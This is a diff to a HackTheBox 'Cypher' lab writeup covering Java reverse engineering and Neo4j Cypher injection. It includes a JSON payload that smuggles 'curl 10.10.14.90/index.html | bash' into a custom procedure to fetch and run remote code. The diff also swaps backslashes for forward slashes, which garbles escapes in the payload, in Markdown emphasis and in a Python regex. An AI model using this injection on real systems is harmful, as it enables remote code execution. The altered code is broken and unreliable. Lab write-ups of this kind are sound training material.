@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Cypher HackTheBox Medium Linux machine writeup covering Java .jar file reverse
   engineering with JD-GUI, Vulnerability analysis of custom Java code, Cypher
@@ -112,7 +112,7 @@ String[] command = { "/bin/sh", "-c", "curl -s -o /dev/null --connect-timeout 1 
 
 <figure><img src="../../../.gitbook/assets/image (533).png" alt=""><figcaption></figcaption></figure>
 
-**Vulnerability**: URL is not escaped, allowing a \*\* shell\*\* injection.
+**Vulnerability**: URL is not escaped, allowing a /*/* shell/*/* injection.
 
 ## Injection Neo4j Cypher
 
@@ -163,7 +163,7 @@ Use the joint injection to call this **custom.getUrlStatusCode**
 
 ```bash
 {
-  "username": "admin' return h.value AS value  UNION CALL custom.getUrlStatusCode(\"127.0.0.1;curl 10.10.14.90/index.html | bash;\") YIELD statusCode AS value  RETURN value ; //",
+  "username": "admin' return h.value AS value  UNION CALL custom.getUrlStatusCode(/"127.0.0.1;curl 10.10.14.90/index.html | bash;/") YIELD statusCode AS value  RETURN value ; //",
   "password": "test"
 }
 ```
@@ -220,7 +220,7 @@ import re
 import sys
 from bbot.cli import main
 if __name__ == '__main__':
-    sys.argv[0] = re.sub(r'(-script\.pyw|\.exe)?$', '', sys.argv[0])
+    sys.argv[0] = re.sub(r'(-script/.pyw|/.exe)?$', '', sys.argv[0])
     sys.exit(main())
 ```
 
